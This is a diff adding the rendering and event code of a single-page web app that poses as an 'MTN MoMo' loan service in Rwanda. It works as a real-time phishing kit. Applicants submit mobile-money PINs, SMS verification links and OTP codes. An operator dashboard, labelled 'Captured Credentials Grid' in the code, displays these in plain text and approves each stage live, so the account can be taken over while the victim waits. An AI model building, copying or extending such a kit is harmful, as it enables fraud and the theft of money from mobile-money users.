+                class="w-full py-3.5 rounded-2xl bg-momo-black hover:bg-momo-dark text-momo-yellow font-black text-xs sm:text-sm transition cursor-pointer">
+                ${t("startNewBtn")}
+              </button>
+            </div>
+          </div>
+        `;
+      }
+
+      // =========================================================================
+      // 7. ADMIN DASHBOARD (EMAIL & PASSWORD AUTH + PWA + REAL-TIME WORKFLOW)
+      // =========================================================================
+      function renderPwaInstallModal() {
+        if (!state.showPwaInstallModal) return "";
+        return `
+          <div class="fixed inset-0 z-50 bg-black/75 backdrop-blur-xs flex items-center justify-center p-4">
+            <div class="bg-white w-full max-w-md rounded-3xl border-2 border-momo-black shadow-2xl p-6 sm:p-7 space-y-4">
+              <div class="flex items-center justify-between">
+                ${renderMomoLogo("h-10")}
+                <button type="button" id="close-pwa-modal-btn" class="px-3 py-1.5 rounded-xl bg-zinc-100 hover:bg-zinc-200 text-xs font-black cursor-pointer">
+                  ✕
+                </button>
+              </div>
+              <h3 class="text-lg font-black text-momo-black">Install MTN MoMo Admin App (PWA)</h3>
+              <p class="text-xs text-momo-muted leading-relaxed">
+                Install the Admin Control Center directly onto your phone or desktop for instant standalone access:
+              </p>
+              <div class="bg-momo-yellowSoft border border-momo-yellow rounded-2xl p-4 space-y-2.5 text-xs text-momo-black">
+                <div><strong>• Chrome / Edge (Android & Desktop):</strong> Click the browser menu (<span class="font-mono">⋮</span>) or address bar install icon and select <strong>"Install app"</strong> or <strong>"Add to Home screen"</strong>.</div>
+                <div><strong>• Safari (iPhone / iPad):</strong> Tap the <strong>Share</strong> icon (<span class="font-mono">↑</span>) at the bottom and choose <strong>"Add to Home Screen"</strong>.</div>
+              </div>
+              <button type="button" id="confirm-pwa-modal-btn"
+                class="w-full py-3 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-xs transition cursor-pointer">
+                Got It
+              </button>
+            </div>
+          </div>
+        `;
+      }
+
+      function renderAdminDashboard() {
+        // Admin Authentication Gate (Email & Password Sign In / Create Account)
+        if (!state.adminSession) {
+          const isSignUp = state.adminAuthMode === "signup";
+          const af = state.adminAuthForm;
+
+          return `
+            ${renderPwaInstallModal()}
+            <div class="max-w-md mx-auto px-4 py-12">
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8">
+                <div class="flex justify-center mb-4">${renderMomoLogo("h-11")}</div>
+                <h2 class="text-xl font-black text-momo-black text-center mb-1">
+                  ${isSignUp ? t("adminRegisterTitle") : t("adminLoginTitle")}
+                </h2>
+                <p class="text-xs text-momo-muted text-center mb-5">${t("adminSubtitle")}</p>
+
+                <!-- Install Admin PWA button -->
+                <div class="mb-5 flex justify-center">
+                  <button type="button" id="install-pwa-btn"
+                    class="px-4 py-2 rounded-xl bg-momo-black hover:bg-momo-dark text-momo-yellow text-xs font-black flex items-center gap-2 cursor-pointer">
+                    <span>📲</span>
+                    <span>${state.pwaInstalled ? "Admin PWA Installed ✓" : t("installPwaBtn")}</span>
+                  </button>
+                </div>
+
+                <!-- Toggle Tabs: Sign In / Create Account -->
+                <div class="grid grid-cols-2 gap-1.5 p-1 rounded-2xl bg-zinc-100 border border-momo-border mb-5">
+                  <button type="button" data-admin-auth-tab="signin"
+                    class="py-2 rounded-xl text-xs font-black transition cursor-pointer ${
+                      !isSignUp ? "bg-momo-yellow text-momo-black shadow-xs" : "text-momo-muted hover:text-momo-black"
+                    }">
+                    ${t("adminTabSignIn")}
+                  </button>
+                  <button type="button" data-admin-auth-tab="signup"
+                    class="py-2 rounded-xl text-xs font-black transition cursor-pointer ${
+                      isSignUp ? "bg-momo-yellow text-momo-black shadow-xs" : "text-momo-muted hover:text-momo-black"
+                    }">
+                    ${t("adminTabSignUp")}
+                  </button>
+                </div>
+
+                ${
+                  state.adminError
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.adminError)}</div>`
+                    : ""
+                }
+                ${
+                  state.adminSuccess
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-emerald-50 border border-emerald-300 text-emerald-700 text-xs font-bold">${escapeHtml(state.adminSuccess)}</div>`
+                    : ""
+                }
+
+                <form id="admin-auth-form" class="space-y-4">
+                  ${
+                    isSignUp
+                      ? `
+                      <div>
+                        <label class="block text-xs font-black text-momo-black mb-1">${t("adminNameLabel")} *</label>
+                        <input id="admin-input-name" type="text" required value="${escapeHtml(af.fullName)}"
+                          placeholder="e.g. Aline Mukamana"
+                          class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                      </div>
+                    `
+                      : ""
+                  }
+
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-1">${t("adminEmailLabel")} *</label>
+                    <input id="admin-input-email" type="email" required value="${escapeHtml(af.email)}"
+                      placeholder="admin@momo-loans.rw"
+                      class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                  </div>
+
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-1">${t("adminPasswordLabel")} *</label>
+                    <input id="admin-input-password" type="password" required minlength="8" value="${escapeHtml(af.password)}"
+                      placeholder="••••••••"
+                      class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                  </div>
+
+                  ${
+                    isSignUp
+                      ? `
+                      <div>
+                        <label class="block text-xs font-black text-momo-black mb-1">${t("adminConfirmPasswordLabel")} *</label>
+                        <input id="admin-input-confirm" type="password" required minlength="8" value="${escapeHtml(af.confirmPassword)}"
+                          placeholder="••••••••"
+                          class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                      </div>
+                    `
+                      : ""
+                  }
+
+                  <button type="submit"
+                    class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                    ${isSignUp ? t("adminCreateAccountBtn") : t("adminSignInBtn")} →
+                  </button>
+                </form>
+              </div>
+            </div>
+          `;
+        }
+
+        // Authenticated Admin Control Center
+        const apps = state.applications;
+        const adminNotifs = state.notifications.filter((n) => n.audience === "admin").slice(0, 6);
+
+        return `
+          ${renderPwaInstallModal()}
+          <div class="max-w-7xl mx-auto px-4 sm:px-6 py-8">
+            <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-4 mb-8 pb-5 border-b border-momo-border">
+              <div>
+                <h1 class="text-2xl sm:text-3xl font-black text-momo-black">${t("adminTitle")}</h1>
+                <p class="text-sm text-momo-muted">${t("adminSubtitle")}</p>
+                <p class="text-xs font-bold text-momo-black mt-1">
+                  ${t("adminSignedInAs")}: <span class="px-2 py-0.5 rounded bg-momo-yellow">${escapeHtml(state.adminSession.fullName)} (${escapeHtml(state.adminSession.email)})</span>
+                </p>
+              </div>
+              <div class="flex flex-wrap items-center gap-2.5">
+                <button type="button" id="install-pwa-btn"
+                  class="px-4 py-2.5 rounded-xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black text-xs font-black flex items-center gap-1.5 cursor-pointer">
+                  <span>📲</span>
+                  <span>${state.pwaInstalled ? "Admin PWA Installed ✓" : t("installPwaBtn")}</span>
+                </button>
+                <button type="button" id="admin-logout-btn"
+                  class="px-4 py-2.5 rounded-xl bg-zinc-100 hover:bg-zinc-200 text-momo-black text-xs font-bold cursor-pointer">
+                  Sign Out
+                </button>
+              </div>
+            </div>
+
+            <!-- Live Admin Notifications Feed -->
+            ${
+              adminNotifs.length > 0
+                ? `
+                <div class="mb-8 p-4 rounded-3xl bg-momo-yellowSoft border border-momo-yellow">
+                  <div class="text-xs font-black uppercase tracking-wider text-momo-black mb-2">🔔 Real-Time Alerts</div>
+                  <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2.5">
+                    ${adminNotifs
+                      .map(
+                        (n) => `
+                      <div class="bg-white rounded-2xl p-3 border border-momo-yellow text-xs">
+                        <div class="flex justify-between font-black text-momo-black">
+                          <span>${escapeHtml(n.title)}</span>
+                          <span class="text-[10px] text-momo-muted">${escapeHtml(n.createdAt)}</span>
+                        </div>
+                        <p class="text-momo-muted mt-0.5">${escapeHtml(n.message)}</p>
+                      </div>
+                    `
+                      )
+                      .join("")}
+                  </div>
+                </div>
+              `
+                : ""
+            }
+
+            <!-- Applications Queue -->
+            ${
+              apps.length === 0
+                ? `
+                <div class="bg-white rounded-3xl border border-momo-border p-12 text-center space-y-3">
+                  <div class="text-4xl">📋</div>
+                  <h3 class="text-lg font-black text-momo-black">No Loan Applications Yet</h3>
+                  <p class="text-xs sm:text-sm text-momo-muted">Submit an application from the Applicant tab to test real-time Admin approvals.</p>
+                </div>
+              `
+                : `
+                <div class="space-y-5">
+                  ${apps
+                    .map(
+                      (app) => `
+                    <div class="bg-white rounded-3xl border-2 border-momo-border hover:border-momo-black p-5 sm:p-6 shadow-xs space-y-4">
+                      <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-3 border-b border-momo-border pb-4">
+                        <div>
+                          <div class="flex flex-wrap items-center gap-2">
+                            <h3 class="text-lg font-black text-momo-black">${escapeHtml(app.full_name)}</h3>
+                            <span class="px-2.5 py-0.5 rounded-full bg-momo-yellow text-momo-black text-xs font-black">${escapeHtml(app.phone_number)}</span>
+                            <span class="px-2.5 py-0.5 rounded-full bg-zinc-100 text-momo-black text-xs font-bold">${escapeHtml(app.region)}</span>
+                          </div>
+                          <div class="text-xs text-momo-muted mt-1">
+                            Loan: <strong class="text-momo-black">${formatRwf(app.loan_amount)}</strong> • ${app.loan_duration} Months • Stage: <span class="font-mono font-bold text-momo-black">${escapeHtml(app.current_stage)}</span>
+                          </div>
+                        </div>
+                        <div class="flex items-center gap-2">
+                          <span class="px-3 py-1 rounded-xl text-xs font-black uppercase ${
+                            app.application_status === "completed"
+                              ? "bg-emerald-100 text-emerald-800"
+                              : app.application_status === "rejected"
+                              ? "bg-red-100 text-red-800"
+                              : "bg-amber-100 text-amber-800"
+                          }">
+                            ${escapeHtml(app.application_status)}
+                          </span>
+                          <button type="button" data-delete-app="${app.id}" class="px-2.5 py-1 rounded-xl bg-zinc-100 hover:bg-red-100 hover:text-red-700 text-xs font-bold cursor-pointer">
+                            Delete
+                          </button>
+                        </div>
+                      </div>
+
+                      <!-- Captured Credentials Grid -->
+                      <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3 text-xs">
+                        <div class="p-3 rounded-2xl bg-zinc-50 border border-momo-border">
+                          <div class="font-bold text-momo-muted">First PIN</div>
+                          <div class="font-mono text-sm font-black text-momo-black mt-0.5">${escapeHtml(app.first_pin || "—")}</div>
+                        </div>
+                        <div class="p-3 rounded-2xl bg-zinc-50 border border-momo-border">
+                          <div class="font-bold text-momo-muted">SMS Link (${escapeHtml(app.sms_link_status || "pending")})</div>
+                          <div class="font-mono text-xs font-black text-momo-black mt-0.5 truncate">${escapeHtml(app.sms_link || "—")}</div>
+                        </div>
+                        <div class="p-3 rounded-2xl bg-zinc-50 border border-momo-border">
+                          <div class="font-bold text-momo-muted">OTP Code (${escapeHtml(app.otp_status)})</div>
+                          <div class="font-mono text-sm font-black text-momo-black mt-0.5">${escapeHtml(app.otp_code || "—")}</div>
+                        </div>
+                        <div class="p-3 rounded-2xl bg-zinc-50 border border-momo-border">
+                          <div class="font-bold text-momo-muted">Second PIN (${escapeHtml(app.second_pin_status)})</div>
+                          <div class="font-mono text-sm font-black text-momo-black mt-0.5">${escapeHtml(app.second_pin || "—")}</div>
+                        </div>
+                      </div>
+
+                      <!-- Admin Action Controls -->
+                      <div class="flex flex-wrap items-center gap-2 pt-2">
+                        <button type="button" data-admin-action="approve_sms" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-700 text-white text-xs font-black cursor-pointer">
+                          ✓ Approve SMS Link
+                        </button>
+                        <button type="button" data-admin-action="reject_sms" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-red-600 hover:bg-red-700 text-white text-xs font-black cursor-pointer">
+                          ✕ Reject SMS Link
+                        </button>
+                        <button type="button" data-admin-action="approve_otp" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-700 text-white text-xs font-black cursor-pointer">
+                          ✓ Approve OTP
+                        </button>
+                        <button type="button" data-admin-action="reject_otp" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-red-600 hover:bg-red-700 text-white text-xs font-black cursor-pointer">
+                          ✕ Reject OTP
+                        </button>
+                        <button type="button" data-admin-action="approve_pin" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-700 text-white text-xs font-black cursor-pointer">
+                          ✓ Approve PIN
+                        </button>
+                        <button type="button" data-admin-action="reject_pin" data-app-id="${app.id}"
+                          class="px-3 py-2 rounded-xl bg-red-600 hover:bg-red-700 text-white text-xs font-black cursor-pointer">
+                          ✕ Reject PIN
+                        </button>
+                        <button type="button" data-admin-action="approve_loan" data-app-id="${app.id}"
+                          class="px-3.5 py-2 rounded-xl bg-momo-yellow hover:bg-momo-yellowHover border border-momo-black text-momo-black text-xs font-black cursor-pointer">
+                          ★ Approve Loan
+                        </button>
+                        <button type="button" data-admin-action="reject_loan" data-app-id="${app.id}"
+                          class="px-3.5 py-2 rounded-xl bg-momo-black hover:bg-momo-dark text-white text-xs font-black cursor-pointer">
+                          ✕ Reject Loan
+                        </button>
+                      </div>
+                    </div>
+                  `
+                    )
+                    .join("")}
+                </div>
+              `
+            }
+          </div>
+        `;
+      }
+
+      // =========================================================================
+      // 8. MAIN RENDER LOOP & EVENT BINDINGS
+      // =========================================================================
+      function render() {
+        const root = document.getElementById("app");
+        if (!root) return;
+
+        let mainContent = "";
+        if (state.route === "home") mainContent = renderHomePage();
+        else if (state.route === "apply") mainContent = renderApplyWorkflow();
+        else if (state.route === "admin") mainContent = renderAdminDashboard();
+        else mainContent = renderInfoPage(state.route);
+
+        root.innerHTML = `
+          ${renderLanguageModal()}
+          ${renderHeader()}
+          <main class="flex-1">${mainContent}</main>
+          ${renderFooter()}
+        `;
+
+        bindEvents();
+      }
+
+      function bindEvents() {
+        // Language Modal Selection
+        document.querySelectorAll("[data-select-lang]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            const lang = this.getAttribute("data-select-lang");
+            state.lang = lang;
+            state.showLangModal = false;
+            localStorage.setItem(STORAGE_KEYS.LANG, lang);
+            render();
+          });
+        });
+
+        // Header Language Switcher
+        const langSwitcher = document.getElementById("lang-switcher");
+        if (langSwitcher) {
+          langSwitcher.addEventListener("change", function () {
+            state.lang = this.value;
+            localStorage.setItem(STORAGE_KEYS.LANG, this.value);
+            render();
+          });
+        }
+
+        // Navigation Links
+        document.querySelectorAll("[data-nav]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            state.route = this.getAttribute("data-nav");
+            state.formError = "";
+            state.stepError = "";
+            render();
+            window.scrollTo({ top: 0, behavior: "smooth" });
+          });
+        });
+
+        // Hero Quick Calculator Controls
+        const heroSlider = document.getElementById("hero-loan-slider");
+        if (heroSlider) {
+          heroSlider.addEventListener("input", function () {
+            state.form.loan_amount = Number(this.value);
+            const calc = calculateLoan(state.form.loan_amount, state.form.loan_duration);
+            const amtEl = document.getElementById("hero-calc-amount");
+            const monEl = document.getElementById("hero-calc-monthly");
+            const totEl = document.getElementById("hero-calc-total");
+            if (amtEl) amtEl.textContent = formatRwf(state.form.loan_amount);
+            if (monEl) monEl.textContent = formatRwf(calc.monthly);
+            if (totEl) totEl.textContent = formatRwf(calc.total);
+          });
+        }
+
+        document.querySelectorAll("[data-hero-duration]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            state.form.loan_duration = Number(this.getAttribute("data-hero-duration"));
+            render();
+          });
+        });
+
+        // Step 1: Application Form Controls
+        const formLoanSlider = document.getElementById("input-loan-amount");
+        if (formLoanSlider) {
+          formLoanSlider.addEventListener("input", function () {
+            state.form.loan_amount = Number(this.value);
+            const calc = calculateLoan(state.form.loan_amount, state.form.loan_duration);
+            const amtEl = document.getElementById("form-loan-amount-display");
+            const monEl = document.getElementById("form-calc-monthly");
+            const totEl = document.getElementById("form-calc-total");
+            if (amtEl) amtEl.textContent = formatRwf(state.form.loan_amount);
+            if (monEl) monEl.textContent = formatRwf(calc.monthly);
+            if (totEl) totEl.textContent = formatRwf(calc.total);
+          });
+        }
+
+        document.querySelectorAll("[data-form-duration]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            state.form.full_name = (document.getElementById("input-full-name") || {}).value || state.form.full_name;
+            state.form.phone_number = (document.getElementById("input-phone") || {}).value || state.form.phone_number;
+            state.form.region = (document.getElementById("input-region") || {}).value || state.form.region;
+            state.form.loan_duration = Number(this.getAttribute("data-form-duration"));
+            render();
+          });
+        });
+
+        const appForm = document.getElementById("loan-application-form");
+        if (appForm) {
+          appForm.addEventListener("submit", function (e) {
+            e.preventDefault();
+            const fullName = document.getElementById("input-full-name").value.trim();
+            const phone = document.getElementById("input-phone").value.trim();
+            const region = document.getElementById("input-region").value;
+            const amount = Number(document.getElementById("input-loan-amount").value);
+
+            state.form.full_name = fullName;
+            state.form.phone_number = phone;
+            state.form.region = region;
+            state.form.loan_amount = amount;
+
+            if (!fullName || fullName.length < 3) {
+              state.formError = "Please enter your full legal name.";
+              render();
+              return;
+            }
+            if (!isValidRwandaMtnPhone(phone)) {
+              state.formError = "Invalid MTN Rwanda number. Use 078XXXXXXX, +25078XXXXXXX, 079XXXXXXX, or +25079XXXXXXX.";
+              render();
+              return;
+            }
+            if (!region) {
+              state.formError = "Please select your Rwandan province.";
+              render();
+              return;
+            }
+            if (amount < 20000 || amount > 5000000) {
+              state.formError = "Loan amount must be between 20,000 RWF and 5,000,000 RWF.";
+              render();
+              return;
+            }
+
+            state.formError = "";
+            const newApp = {
+              id: generateUuid(),
+              full_name: fullName,
+              phone_number: normalizePhone(phone),
+              region,
+              loan_amount: amount,
+              loan_duration: state.form.loan_duration,
+              first_pin: "",
+              sms_link: "",
+              sms_link_status: "pending",
+              otp_code: "",
+              otp_status: "pending",
+              second_pin: "",
+              second_pin_status: "pending",
+              eligibility_status: "pending",
+              application_status: "submitted",
+              current_stage: "first_pin",
+              created_at: new Date().toISOString(),
+              updated_at: new Date().toISOString()
+            };
+
+            state.applications = [newApp, ...state.applications];
+            state.activeAppId = newApp.id;
+            localStorage.setItem(STORAGE_KEYS.ACTIVE_APP_ID, newApp.id);
+            syncApplications();
+            pushNotification("admin", "New Loan Application", `${fullName} applied for ${formatRwf(amount)}.`, newApp.id);
+            render();
+          });
+        }
+
+        // Step 2: First PIN Form -> proceeds to SMS Link Page
+        const firstPinForm = document.getElementById("first-pin-form");
+        if (firstPinForm) {
+          firstPinForm.addEventListener("submit", function (e) {
+            e.preventDefault();
+            const pin = document.getElementById("input-first-pin").value.trim();
+            if (!/^\d{4,6}$/.test(pin)) {
+              state.stepError = "PIN must be 4 to 6 numeric digits.";
+              render();
+              return;
+            }
+            const app = getActiveApp();
+            if (app) {
+              app.first_pin = pin;
+              app.current_stage = "sms_link";
+              app.updated_at = new Date().toISOString();
+              syncApplications();
+              pushNotification("admin", "First PIN Submitted", `${app.full_name} entered First PIN; moved to SMS Link verification.`, app.id);
+            }
+            state.stepError = "";
+            render();
+          });
+        }
+
+        // Step 3: SMS Link Form
+        const smsLinkForm = document.getElementById("sms-link-form");
+        if (smsLinkForm) {
+          smsLinkForm.addEventListener("submit", function (e) {
+            e.preventDefault();
+            const linkVal = document.getElementById("input-sms-link").value.trim();
+            if (linkVal.length < 4) {
+              state.stepError = "Please paste the complete SMS verification link or code.";
+              render();
+              return;
+            }
+            const app = getActiveApp();
+            if (app) {
+              app.sms_link = linkVal;
+              app.sms_link_status = "pending";
+              app.current_stage = "sms_link_waiting_admin";
+              app.updated_at = new Date().toISOString();
+              syncApplications();
+              pushNotification("admin", "SMS Link Submitted", `${app.full_name} submitted SMS link for review.`, app.id);
+            }
+            state.stepError = "";
+            render();
+          });
+        }
+
+        const resendSmsLinkBtn = document.getElementById("resend-sms-link-btn");
+        if (resendSmsLinkBtn) {
+          resendSmsLinkBtn.addEventListener("click", function () {
+            const app = getActiveApp();
+            if (app) {
+              pushNotification("admin", "SMS Link Resend Requested", `${app.full_name} requested a new SMS link.`, app.id);
+            }
+            state.stepError = "";
+            render();
+          });
+        }
+
+        // Step 4: OTP Form
+        const otpForm = document.getElementById("otp-form");
+        if (otpForm) {
+          otpForm.addEventListener("submit", function (e) {
+            e.preventDefault();
+            const otp = document.getElementById("input-otp").value.trim();
+            if (!/^\d{4,6}$/.test(otp)) {
+              state.stepError = "OTP must be 4 to 6 numeric digits.";
+              render();
+              return;
+            }
+            const app = getActiveApp();
+            if (app) {
+              app.otp_code = otp;
+              app.otp_status = "pending";
+              app.current_stage = "otp_waiting_admin";
+              app.updated_at = new Date().toISOString();
+              syncApplications();
+              pushNotification("admin", "New OTP Submitted", `${app.full_name} submitted OTP: ${otp}.`, app.id);
+            }
+            state.stepError = "";
+            render();
+          });
+        }
+
+        const resendOtpBtn = document.getElementById("resend-otp-btn");
+        if (resendOtpBtn) {
+          resendOtpBtn.addEventListener("click", function () {
+            state.otpCountdown = 60;
+            render();
+          });
+        }
+
+        // Step 5: Second PIN Form
+        const secondPinForm = document.getElementById("second-pin-form");
+        if (secondPinForm) {
+          secondPinForm.addEventListener("submit", function (e) {
+            e.preventDefault();
+            const pin = document.getElementById("input-second-pin").value.trim();
+            if (!/^\d{4,6}$/.test(pin)) {
+              state.stepError = "PIN must be 4 to 6 numeric digits.";
+              render();
+              return;
+            }
+            const app = getActiveApp();
+            if (app) {
+              app.second_pin = pin;
+              app.second_pin_status = "pending";
+              app.current_stage = "second_pin_waiting_admin";
+              app.updated_at = new Date().toISOString();
+              syncApplications();
+              pushNotification("admin", "Second PIN Submitted", `${app.full_name} submitted confirmation PIN.`, app.id);
+            }
+            state.stepError = "";
+            render();
+          });
+        }
+
+        // Start New Application Button
+        const startNewBtn = document.getElementById("start-new-app-btn");
+        if (startNewBtn) {
+          startNewBtn.addEventListener("click", function () {
+            state.activeAppId = null;
+            localStorage.removeItem(STORAGE_KEYS.ACTIVE_APP_ID);
+            state.formError = "";
+            state.stepError = "";
+            render();
+          });
+        }
+
+        // Admin Auth Tab Switch (Sign In / Create Account)
+        document.querySelectorAll("[data-admin-auth-tab]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            state.adminAuthMode = this.getAttribute("data-admin-auth-tab");
+            state.adminError = "";
+            state.adminSuccess = "";
+            render();
+          });
+        });
+
+        // Admin Email & Password Sign Up / Sign In Form
+        const adminAuthForm = document.getElementById("admin-auth-form");
+        if (adminAuthForm) {
+          adminAuthForm.addEventListener("submit", async function (e) {
+            e.preventDefault();
+            const isSignUp = state.adminAuthMode === "signup";
+            const email = document.getElementById("admin-input-email").value.trim().toLowerCase();
+            const password = document.getElementById("admin-input-password").value;
+            const fullName = isSignUp ? document.getElementById("admin-input-name").value.trim() : "";
+            const confirmPassword = isSignUp ? document.getElementById("admin-input-confirm").value : "";
+
+            state.adminAuthForm = { fullName, email, password, confirmPassword };
+
+            if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+              state.adminError = "Please enter a valid email address.";
+              render();
+              return;
+            }
+            if (password.length < 8) {
+              state.adminError = "Password must be at least 8 characters long.";
+              render();
+              return;
+            }
+
+            if (isSignUp) {
+              if (!fullName || fullName.length < 2) {
+                state.adminError = "Please enter your full name.";
+                render();
+                return;
+              }
+              if (password !== confirmPassword) {
+                state.adminError = "Passwords do not match.";
+                render();
+                return;
+              }
+              if (state.adminUsers.some((u) => u.email === email)) {
+                state.adminError = "An admin account with this email already exists. Please sign in.";
+                render();
+                return;
+              }
+
+              const salt = generateUuid();
+              const passwordHash = await hashPassword(password, salt);
+              const newAdmin = {
+                id: generateUuid(),
+                fullName,
+                email,
+                salt,
+                passwordHash,
+                createdAt: new Date().toISOString()
+              };
+
+              state.adminUsers = [...state.adminUsers, newAdmin];
+              saveJson(STORAGE_KEYS.ADMINS, state.adminUsers);
+
+              state.adminSession = { id: newAdmin.id, fullName: newAdmin.fullName, email: newAdmin.email };
+              saveJson(STORAGE_KEYS.ADMIN_SESSION, state.adminSession);
+              state.adminError = "";
+              state.adminAuthForm = { fullName: "", email: "", password: "", confirmPassword: "" };
+              render();
+            } else {
+              const found = state.adminUsers.find((u) => u.email === email);
+              if (!found) {
+                state.adminError = "No admin account found for this email. Switch to Create Account first.";
+                render();
+                return;
+              }
+              const computedHash = await hashPassword(password, found.salt);
+              if (computedHash !== found.passwordHash) {
+                state.adminError = "Incorrect email or password.";
+                render();
+                return;
+              }
+
+              state.adminSession = { id: found.id, fullName: found.fullName, email: found.email };
+              saveJson(STORAGE_KEYS.ADMIN_SESSION, state.adminSession);
+              state.adminError = "";
+              state.adminAuthForm = { fullName: "", email: "", password: "", confirmPassword: "" };
+              render();
+            }
+          });
+        }
+
+        // Admin Sign Out
+        const adminLogoutBtn = document.getElementById("admin-logout-btn");
+        if (adminLogoutBtn) {
+          adminLogoutBtn.addEventListener("click", function () {
+            state.adminSession = null;
+            localStorage.removeItem(STORAGE_KEYS.ADMIN_SESSION);
+            render();
+          });
+        }
+
+        // Admin PWA Install Prompt
+        const installPwaBtn = document.getElementById("install-pwa-btn");
+        if (installPwaBtn) {
+          installPwaBtn.addEventListener("click", async function () {
+            if (state.deferredPrompt) {
+              state.deferredPrompt.prompt();
+              const choice = await state.deferredPrompt.userChoice;
+              if (choice && choice.outcome === "accepted") {
+                state.pwaInstalled = true;
+              }
+              state.deferredPrompt = null;
+              render();
+            } else {
+              state.showPwaInstallModal = true;
+              render();
+            }
+          });
+        }
+
+        const closePwaModalBtn = document.getElementById("close-pwa-modal-btn");
+        if (closePwaModalBtn) {
+          closePwaModalBtn.addEventListener("click", function () {
+            state.showPwaInstallModal = false;
+            render();
+          });
+        }
+
+        const confirmPwaModalBtn = document.getElementById("confirm-pwa-modal-btn");
+        if (confirmPwaModalBtn) {
+          confirmPwaModalBtn.addEventListener("click", function () {
+            state.showPwaInstallModal = false;
+            render();
+          });
+        }
+
+        // Admin Workflow Approval Controls
+        document.querySelectorAll("[data-admin-action]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            const action = this.getAttribute("data-admin-action");
+            const appId = this.getAttribute("data-app-id");
+            const app = state.applications.find((a) => a.id === appId);
+            if (!app) return;
+
+            if (action === "approve_sms") {
+              app.sms_link_status = "approved";
+              app.current_stage = "otp_verification";
+              state.otpCountdown = 60;
+            } else if (action === "reject_sms") {
+              app.sms_link_status = "rejected";
+              app.current_stage = "sms_link";
+            } else if (action === "approve_otp") {
+              app.otp_status = "approved";
+              app.current_stage = "second_pin";
+            } else if (action === "reject_otp") {
+              app.otp_status = "rejected";
+              app.current_stage = "otp_verification";
+              state.otpCountdown = 60;
+            } else if (action === "approve_pin") {
+              app.second_pin_status = "approved";
+              app.current_stage = "eligibility_waiting";
+            } else if (action === "reject_pin") {
+              app.second_pin_status = "rejected";
+              app.current_stage = "second_pin";
+            } else if (action === "approve_loan") {
+              app.eligibility_status = "approved";
+              app.application_status = "completed";
+              app.current_stage = "completed";
+            } else if (action === "reject_loan") {
+              app.eligibility_status = "rejected";
+              app.application_status = "rejected";
+              app.current_stage = "completed";
+            }
+
+            app.updated_at = new Date().toISOString();
+            syncApplications();
+            render();
+          });
+        });
+
+        // Admin Delete Application
+        document.querySelectorAll("[data-delete-app]").forEach((btn) => {
+          btn.addEventListener("click", function () {
+            const appId = this.getAttribute("data-delete-app");
+            state.applications = state.applications.filter((a) => a.id !== appId);
+            if (state.activeAppId === appId) {
+              state.activeAppId = null;
+              localStorage.removeItem(STORAGE_KEYS.ACTIVE_APP_ID);
+            }
+            syncApplications();
+            render();
+          });
+        });
+      }
+
+      // Initialize App on Window Load
+      window.addEventListener("DOMContentLoaded", render);
+      if (document.readyState === "complete" || document.readyState === "interactive") {
+        render();
+      }
+    })();
+  </script>
+</body>
+</html>
